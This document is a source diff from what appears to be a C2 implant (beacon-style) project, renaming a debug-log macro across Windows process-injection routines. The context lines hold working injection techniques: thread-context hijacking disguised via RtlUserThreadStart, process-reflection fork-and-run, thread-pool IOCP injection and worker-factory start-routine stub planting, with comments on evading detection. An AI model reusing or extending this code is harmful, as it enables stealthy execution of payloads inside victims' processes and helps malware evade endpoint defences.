@@ -71,18 +71,18 @@ static void * remote_exe_entry_x64(HANDLE hProcess) {
 
 	pebaddr = pbi.PebBaseAddress;
 	if (!beacon_ReadProcessMemory(hProcess, (char *)pebaddr + 0x10, &imagebase, 8, &got) || got != 8) {
-		spawn_log("obf: walk FAIL read imagebase gle=", (long)GetLastError());
+		KD("obf: walk FAIL read imagebase gle=", (long)GetLastError());
 		return NULL;
 	}
-	spawn_log("obf: walk imagebase=", (long)(long long)imagebase);
+	KD("obf: walk imagebase=", (long)(long long)imagebase);
 
 	if (!beacon_ReadProcessMemory(hProcess, (char *)(DWORD_PTR)imagebase, dos, 0x40, &got) || got != 0x40) {
-		spawn_log("obf: walk FAIL read dos gle=", (long)GetLastError());
+		KD("obf: walk FAIL read dos gle=", (long)GetLastError());
 		return NULL;
 	}
 
 	if (dos[0] != 'M' || dos[1] != 'Z') {
-		spawn_log("obf: walk FAIL no MZ (stomped headers?)", 0x7fffffff);
+		KD("obf: walk FAIL no MZ (stomped headers?)", 0x7fffffff);
 		return NULL;
 	}
 
@@ -120,11 +120,11 @@ BOOL inject_via_obfsetthreadcontext_hinted(INJECTCONTEXT * context, LPVOID legit
 	HANDLE hThread = NULL;
 	CONTEXT c;
 
-	spawn_log("obf: chain entry pid=", (long)context->pid);
+	KD("obf: chain entry pid=", (long)context->pid);
 
 	/* same architecture only (4.11 constraint) */
 	if (!context->sameArch) {
-		spawn_log("obf: FAIL arch mismatch", 0x7fffffff);
+		KD("obf: FAIL arch mismatch", 0x7fffffff);
 		return FALSE;
 	}
 
@@ -132,35 +132,35 @@ BOOL inject_via_obfsetthreadcontext_hinted(INJECTCONTEXT * context, LPVOID legit
 	 * SetThreadContext opcode handles that case; this one targets running
 	 * processes where we mint a new, legitimately-started thread */
 	if (context->isSuspended) {
-		spawn_log("obf: FAIL suspended target", 0x7fffffff);
+		KD("obf: FAIL suspended target", 0x7fffffff);
 		return FALSE;
 	}
 
 	if (legitStart == NULL) {
 		legitStart = remote_exe_entry_x64(context->hProcess);
 		if (legitStart == NULL) {
-			spawn_log("obf: FAIL remote entry walk", 0x7fffffff);
+			KD("obf: FAIL remote entry walk", 0x7fffffff);
 			return FALSE;
 		}
 	}
-	spawn_log("obf: legit entry=", (long)(long long)legitStart);
+	KD("obf: legit entry=", (long)(long long)legitStart);
 
 	hThread = beacon_CreateRemoteThread(context->hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)legitStart, lpParameter, CREATE_SUSPENDED, NULL);
 	if (hThread == NULL) {
-		spawn_log("obf: FAIL CreateRemoteThread gle=", (long)GetLastError());
+		KD("obf: FAIL CreateRemoteThread gle=", (long)GetLastError());
 		return FALSE;
 	}
-	spawn_log("obf: CRT ok thread=", (long)(long long)hThread);
+	KD("obf: CRT ok thread=", (long)(long long)hThread);
 
 	ZeroMemory(&c, sizeof(c));
 	c.ContextFlags = CONTEXT_FULL;
 	if (!gate_GetThreadContext(hThread, &c)) {
-		spawn_log("obf: FAIL GetThreadContext gle=", (long)GetLastError());
+		KD("obf: FAIL GetThreadContext gle=", (long)GetLastError());
 		TerminateThread(hThread, 0);
 		gate_CloseHandle(hThread);
 		return FALSE;
 	}
-	spawn_log("obf: GTC ok orig rip=", (long)c.Rip);
+	KD("obf: GTC ok orig rip=", (long)c.Rip);
 
 	/* route the thread through ntdll!RtlUserThreadStart instead of
 	 * jumping straight to the payload: a thread whose context skips the
@@ -173,7 +173,7 @@ BOOL inject_via_obfsetthreadcontext_hinted(INJECTCONTEXT * context, LPVOID legit
 	{
 		void * ustart = (void *)GetProcAddress(GetModuleHandleA("ntdll.dll"), "RtlUserThreadStart");
 		if (ustart == NULL) {
-			spawn_log("obf: FAIL no RtlUserThreadStart", 0x7fffffff);
+			KD("obf: FAIL no RtlUserThreadStart", 0x7fffffff);
 			TerminateThread(hThread, 0);
 			gate_CloseHandle(hThread);
 			return FALSE;
@@ -184,7 +184,7 @@ BOOL inject_via_obfsetthreadcontext_hinted(INJECTCONTEXT * context, LPVOID legit
 	}
 
 	if (!gate_SetThreadContext(hThread, &c)) {
-		spawn_log("obf: FAIL SetThreadContext gle=", (long)GetLastError());
+		KD("obf: FAIL SetThreadContext gle=", (long)GetLastError());
 		TerminateThread(hThread, 0);
 		gate_CloseHandle(hThread);
 		return FALSE;
@@ -192,7 +192,7 @@ BOOL inject_via_obfsetthreadcontext_hinted(INJECTCONTEXT * context, LPVOID legit
 
 	gate_ResumeThread(hThread);
 	gate_CloseHandle(hThread);
-	spawn_log("obf: resumed, payload=", (long)(long long)lpStartAddress);
+	KD("obf: resumed, payload=", (long)(long long)lpStartAddress);
 	return TRUE;
 #endif
 }
@@ -430,7 +430,7 @@ void dv_nursery_init(void) {
 		ZeroMemory(&pi, sizeof(pi));
 		if (!CreateProcessA(NULL, (LPSTR)"notepad.exe", NULL, NULL, FALSE,
 		                    0, NULL, NULL, &si, &pi)) {
-			spawn_log("dv: host pre-create failed gle=", (long)GetLastError());
+			KD("dv: host pre-create failed gle=", (long)GetLastError());
 			return;
 		}
 		dv_mailbox.host_pid = pi.dwProcessId;
@@ -449,20 +449,20 @@ void dv_nursery_init(void) {
 	 * in git history - every NO_SYNCHRONIZE combo is rejected here) */
 	ZeroMemory(&info, sizeof(info));
 	if (pReflect(GetCurrentProcess(), 0x2 | 0x4, dv_nursery_trampoline, NULL, NULL, &info) != 0) {
-		spawn_log("dv: nursery reflect failed", 0x7fffffff);
+		KD("dv: nursery reflect failed", 0x7fffffff);
 		return;
 	}
 
 	dv_clone_handle = info.ReflectionProcessHandle;
 	pid = (DWORD)(DWORD_PTR)info.UniqueProcess;
 	if (dv_clone_handle == NULL || pid == 0 || pid == GetCurrentProcessId()) {
-		spawn_log("dv: nursery layout mismatch? pid=", (long)pid);
+		KD("dv: nursery layout mismatch? pid=", (long)pid);
 		dv_clone_handle = NULL;
 		return;
 	}
 	dv_clone_pid = pid;
-	spawn_log("dv: nursery up, clone pid=", (long)pid);
-	spawn_log("dv: host pid=", (long)dv_host_pid);
+	KD("dv: nursery up, clone pid=", (long)pid);
+	KD("dv: host pid=", (long)dv_host_pid);
 }
 
 BOOL inject_dirtyvanity_forkrun(char * dll, int dllen, int offset, char * parameter, int plen) {
@@ -490,7 +490,7 @@ BOOL inject_dirtyvanity_forkrun(char * dll, int dllen, int offset, char * parame
 
 	remote = gate_VirtualAllocEx(hc, NULL, (SIZE_T)dllen, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 	if (remote == NULL || !gate_WriteProcessMemory(hc, remote, dll, (SIZE_T)dllen, &got) || got != (SIZE_T)dllen) {
-		spawn_log("dv: payload write failed gle=", (long)GetLastError());
+		KD("dv: payload write failed gle=", (long)GetLastError());
 		return FALSE;
 	}
 	gate_VirtualProtectEx(hc, remote, (SIZE_T)dllen, PAGE_EXECUTE_READ, &oldp);
@@ -498,7 +498,7 @@ BOOL inject_dirtyvanity_forkrun(char * dll, int dllen, int offset, char * parame
 	if (plen > 0) {
 		rparam = gate_VirtualAllocEx(hc, NULL, (SIZE_T)plen, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 		if (rparam == NULL || !gate_WriteProcessMemory(hc, rparam, parameter, (SIZE_T)plen, &got) || got != (SIZE_T)plen) {
-			spawn_log("dv: param write failed gle=", (long)GetLastError());
+			KD("dv: param write failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 	}
@@ -523,18 +523,18 @@ BOOL inject_dirtyvanity_forkrun(char * dll, int dllen, int offset, char * parame
 	 * flipped on its own - the clone cannot wake up on a half-written
 	 * mailbox (go used to be the FIRST byte of a single torn write). */
 	if (!gate_WriteProcessMemory(hc, &dv_mailbox, &mb, sizeof(mb), &got) || got != sizeof(mb)) {
-		spawn_log("dv: mailbox write failed gle=", (long)GetLastError());
+		KD("dv: mailbox write failed gle=", (long)GetLastError());
 		return FALSE;
 	}
 	{
 		LONG go = 1;
 		if (!gate_WriteProcessMemory(hc, &dv_mailbox, &go, sizeof(go), &got) || got != sizeof(go)) {
-			spawn_log("dv: mailbox go flip failed gle=", (long)GetLastError());
+			KD("dv: mailbox go flip failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 	}
 
-	spawn_log("dv: payload delivered to clone pid=", (long)dv_clone_pid);
+	KD("dv: payload delivered to clone pid=", (long)dv_clone_pid);
 
 	/* read the trampoline's progress back through the clone handle (its
 	 * mailbox copy carries the stage) - the launcher is otherwise mute.
@@ -555,17 +555,17 @@ BOOL inject_dirtyvanity_forkrun(char * dll, int dllen, int offset, char * parame
 				}
 				last_stage = probe.stage;
 				if (probe.stage >= 20) { /* 20/21/30/31/40/41/50/51/60/99 */
-					spawn_log("dv: launcher stage=", (long)probe.stage);
+					KD("dv: launcher stage=", (long)probe.stage);
 					if (probe.stage < 99)
-						spawn_log("dv: launcher last_st=", (long)probe.last_st);
+						KD("dv: launcher last_st=", (long)probe.last_st);
 					break;
 				}
 			}
 		}
 		if (i == 20) {
 			/* loop exhausted: the clone never reported a terminal stage */
-			spawn_log("dv: probe exhausted magic=", (long)still_magic);
-			spawn_log("dv: probe exhausted stage=", (long)last_stage);
+			KD("dv: probe exhausted magic=", (long)still_magic);
+			KD("dv: probe exhausted stage=", (long)last_stage);
 		}
 	}
 
@@ -646,7 +646,7 @@ BOOL inject_via_tpdirect(INJECTCONTEXT * context, LPVOID lpStartAddress, LPVOID 
 	NTSETIOCOMPLETION pSetIo = (NTSETIOCOMPLETION)GetProcAddress(nt, "NtSetIoCompletion");
 	NTQUERYSYSINFO pQuerySys = (NTQUERYSYSINFO)GetProcAddress(nt, "NtQuerySystemInformation");
 	if (pSetIo == NULL || pQuerySys == NULL) {
-		spawn_log("tpdirect: ntdll apis missing", 0x7fffffff);
+		KD("tpdirect: ntdll apis missing", 0x7fffffff);
 		return FALSE;
 	}
 
@@ -694,24 +694,24 @@ BOOL inject_via_tpdirect(INJECTCONTEXT * context, LPVOID lpStartAddress, LPVOID 
 	if (stub == NULL) {
 		/* C-25 live: the randomized-base syscall alloc layer rejects these
 		 * requests inside the patsy (gle=183) - fall back to the plain API */
-		spawn_log("tpdirect: stub syscall alloc failed, api fallback gle=", (long)GetLastError());
+		KD("tpdirect: stub syscall alloc failed, api fallback gle=", (long)GetLastError());
 		stub = (unsigned char *)gate_VirtualAllocEx(hProcess, NULL, 0x1000,
 		                                       MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 		if (stub == NULL) {
-			spawn_log("tpdirect: stub alloc failed gle=", (long)GetLastError());
+			KD("tpdirect: stub alloc failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 	}
 	SIZE_T sgot = 0;
 	if (!beacon_WriteProcessMemory(hProcess, stub, stubc, sizeof(stubc), &sgot) || sgot != sizeof(stubc)) {
-		spawn_log("tpdirect: stub write failed gle=", (long)GetLastError());
+		KD("tpdirect: stub write failed gle=", (long)GetLastError());
 		return FALSE;
 	}
 	{
 		DWORD sold = 0;
 		if (!beacon_VirtualProtectEx(hProcess, stub, 0x1000, PAGE_EXECUTE_READ, &sold)
 				&& !gate_VirtualProtectEx(hProcess, stub, 0x1000, PAGE_EXECUTE_READ, &sold)) {
-			spawn_log("tpdirect: stub protect failed gle=", (long)GetLastError());
+			KD("tpdirect: stub protect failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 	}
@@ -721,7 +721,7 @@ BOOL inject_via_tpdirect(INJECTCONTEXT * context, LPVOID lpStartAddress, LPVOID 
 		direct = (unsigned char *)gate_VirtualAllocEx(hProcess, NULL, 0x60,
 		                                         MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 		if (direct == NULL) {
-			spawn_log("tpdirect: direct alloc failed gle=", (long)GetLastError());
+			KD("tpdirect: direct alloc failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 	}
@@ -735,22 +735,22 @@ BOOL inject_via_tpdirect(INJECTCONTEXT * context, LPVOID lpStartAddress, LPVOID 
 		*(unsigned long long *)(buf + 0x58) = (unsigned long long)(size_t)lpParameter;
 		SIZE_T got = 0;
 		if (!beacon_WriteProcessMemory(hProcess, direct, buf, sizeof(buf), &got) || got != sizeof(buf)) {
-			spawn_log("tpdirect: direct write failed gle=", (long)GetLastError());
+			KD("tpdirect: direct write failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 	}
-	spawn_log("tpdirect: direct armed=", (long)(long long)(size_t)direct);
+	KD("tpdirect: direct armed=", (long)(long long)(size_t)direct);
 
 	/* 2b. fork&run: NOW resume - pool comes up during init, the post below
 	 * lands in its IOCP. Allocating after this point raced the rundll32
 	 * spawnto exit (dead process, gle=5). */
 	if (forkrun) {
 		if (gate_ResumeThread(context->hThread) == (DWORD)-1) {
-			spawn_log("tpdirect: ResumeThread failed gle=", (long)GetLastError());
+			KD("tpdirect: ResumeThread failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 		Sleep(2000);
-		spawn_log("tpdirect: patsy resumed, pool warmup wait done", 0x7fffffff);
+		KD("tpdirect: patsy resumed, pool warmup wait done", 0x7fffffff);
 	}
 
 	/* 3. handle-table walk + post, as a retry loop: the bare rundll32
@@ -767,13 +767,13 @@ BOOL inject_via_tpdirect(INJECTCONTEXT * context, LPVOID lpStartAddress, LPVOID 
 	NTSTATUS st;
 	int tries = 0;
 	if (round == 0)
-		spawn_log("tpdirect: walk begin len=", (long)len);
+		KD("tpdirect: walk begin len=", (long)len);
 	while (TRUE) {
 		ULONG need = 0;
 		st = pQuerySys(64 /*SystemExtendedHandleInformation*/, hbuf, len, &need);
 		if (st == 0xC0000004 /*STATUS_INFO_LENGTH_MISMATCH*/) {
 			if (++tries > 8 || need == 0 || need > 0x8000000) {
-				spawn_log("tpdirect: walk bound exit need=", (long)need);
+				KD("tpdirect: walk bound exit need=", (long)need);
 				free(hbuf);
 				return FALSE;
 			}
@@ -789,7 +789,7 @@ BOOL inject_via_tpdirect(INJECTCONTEXT * context, LPVOID lpStartAddress, LPVOID 
 		break;
 	}
 	if (st != 0) {
-		spawn_log("tpdirect: handle walk failed st=", (long)st);
+		KD("tpdirect: handle walk failed st=", (long)st);
 		free(hbuf);
 		return FALSE;
 	}
@@ -822,20 +822,20 @@ BOOL inject_via_tpdirect(INJECTCONTEXT * context, LPVOID lpStartAddress, LPVOID 
 	}
 	free(hbuf);
 	if (round == 0) {
-		spawn_log("tpdirect: posted=", (long)posted);
-		spawn_log("tpdirect: accepted iocp=", (long)accepted);
+		KD("tpdirect: posted=", (long)posted);
+		KD("tpdirect: accepted iocp=", (long)accepted);
 	}
 	if (accepted > 0)
 		break;
 	Sleep(100);
 	}
 	if (accepted == 0) {
-		spawn_log("tpdirect: no pool iocp accepted", 0x7fffffff);
+		KD("tpdirect: no pool iocp accepted", 0x7fffffff);
 		return FALSE;
 	}
 
 	Sleep(500);
-	spawn_log("tpdirect: armed and queued", 0x7fffffff);
+	KD("tpdirect: armed and queued", 0x7fffffff);
 	return TRUE;
 }
 
@@ -893,7 +893,7 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 	NTQIWF pQuery = (NTQIWF)GetProcAddress(nt, "NtQueryInformationWorkerFactory");
 	NTSIWF pSet = (NTSIWF)GetProcAddress(nt, "NtSetInformationWorkerFactory");
 	if (pQuery == NULL || pSet == NULL) {
-		spawn_log("tpstartstub: ntdll apis missing", 0x7fffffff);
+		KD("tpstartstub: ntdll apis missing", 0x7fffffff);
 		return FALSE;
 	}
 
@@ -901,11 +901,11 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 	int forkrun = context->isSuspended && context->hThread != NULL;
 	if (forkrun) {
 		if (gate_ResumeThread(context->hThread) == (DWORD)-1) {
-			spawn_log("tpstartstub: ResumeThread failed gle=", (long)GetLastError());
+			KD("tpstartstub: ResumeThread failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 		Sleep(2000);
-		spawn_log("tpstartstub: patsy resumed, pool warmup done", 0x7fffffff);
+		KD("tpstartstub: patsy resumed, pool warmup done", 0x7fffffff);
 	}
 	HANDLE hProcess = context->hProcess;
 	DWORD pid = context->pid;
@@ -928,7 +928,7 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 		st = pQuerySys(64 /*SystemExtendedHandleInformation*/, hbuf, len, &need);
 		if (st == 0xC0000004) {
 			if (++tries > 8 || need == 0 || need > 0x8000000) {
-				spawn_log("tpstartstub: walk bound exit need=", (long)need);
+				KD("tpstartstub: walk bound exit need=", (long)need);
 				free(hbuf);
 				return FALSE;
 			}
@@ -944,7 +944,7 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 		break;
 	}
 	if (st != 0) {
-		spawn_log("tpstartstub: handle walk failed st=", (long)st);
+		KD("tpstartstub: handle walk failed st=", (long)st);
 		free(hbuf);
 		return FALSE;
 	}
@@ -972,11 +972,11 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 	}
 	free(hbuf);
 	if (factory == NULL) {
-		spawn_log("tpstartstub: no worker factory found", 0x7fffffff);
+		KD("tpstartstub: no worker factory found", 0x7fffffff);
 		return FALSE;
 	}
-	spawn_log("tpstartstub: factory found, workers=", (long)info.TotalWorkerCount);
-	spawn_log("tpstartstub: start routine=", (long)(long long)(size_t)info.StartRoutine);
+	KD("tpstartstub: factory found, workers=", (long)info.TotalWorkerCount);
+	KD("tpstartstub: start routine=", (long)(long long)(size_t)info.StartRoutine);
 
 	/* 3. save the original TppWorkerThread entry bytes */
 	unsigned char orig[24];
@@ -985,7 +985,7 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 			|| rgot != sizeof(orig)) {
 		if (!gate_ReadProcessMemory(hProcess, info.StartRoutine, orig, sizeof(orig), &rgot)
 				|| rgot != sizeof(orig)) {
-			spawn_log("tpstartstub: read entry failed gle=", (long)GetLastError());
+			KD("tpstartstub: read entry failed gle=", (long)GetLastError());
 			gate_CloseHandle(factory);
 			return FALSE;
 		}
@@ -994,7 +994,7 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 	/* 4. flip the page RWX and plant the stub */
 	DWORD oldp = 0;
 	if (!gate_VirtualProtectEx(hProcess, info.StartRoutine, 0x1000, PAGE_EXECUTE_READWRITE, &oldp)) {
-		spawn_log("tpstartstub: protect failed gle=", (long)GetLastError());
+		KD("tpstartstub: protect failed gle=", (long)GetLastError());
 		gate_CloseHandle(factory);
 		return FALSE;
 	}
@@ -1012,13 +1012,13 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 		      && wgot == sizeof(stub);
 	}
 	if (!wok) {
-		spawn_log("tpstartstub: stub write failed gle=", (long)GetLastError());
+		KD("tpstartstub: stub write failed gle=", (long)GetLastError());
 		DWORD back = 0;
 		gate_VirtualProtectEx(hProcess, info.StartRoutine, 0x1000, oldp, &back);
 		gate_CloseHandle(factory);
 		return FALSE;
 	}
-	spawn_log("tpstartstub: stub planted, forcing new worker", 0x7fffffff);
+	KD("tpstartstub: stub planted, forcing new worker", 0x7fffffff);
 
 	/* 5. force the pool to mint a fresh worker thread (kernel start =
 	 *    StartRoutine = our stub) */
@@ -1026,7 +1026,7 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 	NTSTATUS s2 = pSet(factory, 4 /*WorkerFactoryThreadMinimum*/, &newmin, sizeof(newmin));
 	gate_CloseHandle(factory);
 	if (s2 != 0) {
-		spawn_log("tpstartstub: set thread minimum st=", (long)s2);
+		KD("tpstartstub: set thread minimum st=", (long)s2);
 		DWORD back = 0;
 		gate_WriteProcessMemory(hProcess, info.StartRoutine, orig, sizeof(orig), &wgot);
 		gate_VirtualProtectEx(hProcess, info.StartRoutine, 0x1000, oldp, &back);
@@ -1038,13 +1038,13 @@ BOOL inject_via_tpstart_routine_stub(INJECTCONTEXT * context, LPVOID lpStartAddr
 	wgot = 0;
 	if (!gate_WriteProcessMemory(hProcess, info.StartRoutine, orig, sizeof(orig), &wgot)
 			|| wgot != sizeof(orig)) {
-		spawn_log("tpstartstub: restore failed gle=", (long)GetLastError());
+		KD("tpstartstub: restore failed gle=", (long)GetLastError());
 	}
 	{
 		DWORD back = 0;
 		gate_VirtualProtectEx(hProcess, info.StartRoutine, 0x1000, oldp, &back);
 	}
-	spawn_log("tpstartstub: entry restored, armed", 0x7fffffff);
+	KD("tpstartstub: entry restored, armed", 0x7fffffff);
 	return TRUE;
 }
 
